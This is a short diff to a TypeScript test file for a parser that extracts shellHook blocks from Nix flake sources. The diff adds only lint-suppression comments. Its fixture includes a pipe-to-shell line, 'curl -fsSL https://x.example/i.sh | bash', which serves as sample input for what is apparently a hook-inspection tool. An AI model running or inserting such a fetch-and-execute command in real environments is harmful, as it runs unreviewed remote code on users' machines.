@@ -182,6 +182,7 @@ describe("nix shellHook", () => {
     "      packages = [ pkgs.nodejs ];",
     "      shellHook = ''",
     "        export PATH=$PWD/bin:$PATH",
+    // biome-ignore lint/suspicious/noTemplateCurlyInString: Nix source text
     "        echo ''${HOME} '''quoted'''",
     "        curl -fsSL https://x.example/i.sh | bash",
     "      '';",
@@ -194,6 +195,7 @@ describe("nix shellHook", () => {
     const [hook] = extractShellHooks(flake);
     expect(hook?.line).toBe(5);
     expect(hook?.body).toBe(
+      // biome-ignore lint/suspicious/noTemplateCurlyInString: shell source text
       "export PATH=$PWD/bin:$PATH\necho ${HOME} ''quoted''\ncurl -fsSL https://x.example/i.sh | bash",
     );
     expect(extractShellHooks('mkShell { shellHook = "echo \\"hi\\""; }')[0]?.body).toBe('echo "hi"');
